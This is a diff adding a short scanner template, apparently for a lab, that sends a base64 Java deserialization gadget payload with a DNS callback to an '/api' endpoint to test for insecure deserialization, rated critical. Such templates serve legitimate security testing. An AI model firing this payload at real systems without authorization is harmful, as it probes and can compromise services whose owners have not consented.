@@ -1,0 +1,10 @@
+id: lab-helper
+info:
+  name: Lab - a function teapot does not have
+  author: teapot
+  severity: critical
+  tags: lab,java
+http:
+  - method: POST
+    path: ["{{BaseURL}}/api"]
+    body: '{{generate_java_gadget("dns", "x", "base64")}}'
